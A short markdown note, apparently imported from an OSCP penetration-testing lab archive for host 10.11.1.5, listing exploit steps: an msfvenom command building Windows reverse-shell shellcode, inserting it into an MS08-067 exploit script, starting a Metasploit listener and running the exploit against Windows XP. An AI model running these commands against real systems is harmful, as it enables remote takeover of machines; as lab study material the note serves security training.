@@ -1,0 +1,13 @@
+# command
+
+> Imported from `/tmp/opencode/htb_archives/oscp/OSCP Writeups/lab/10.11.1.5/command.txt`
+> Category: `misc`
+
+msfvenom -p windows/shell_reverse_tcp LHOST=IP LPORT=PORT EXITFUNC=thread -b "\x00\x0a\x0d\x5c\x5f\x2f\x2e\x40" -f c -a x86 --platform windows
+
+insert shellcode in ms08-067.py
+
+start listner: use exploit/multi/handler with payload windows/meterpreter/reverse_tcp
+
+python ms08-067.py IP 1 PORT
+1 = Windows XP SP0/SP1
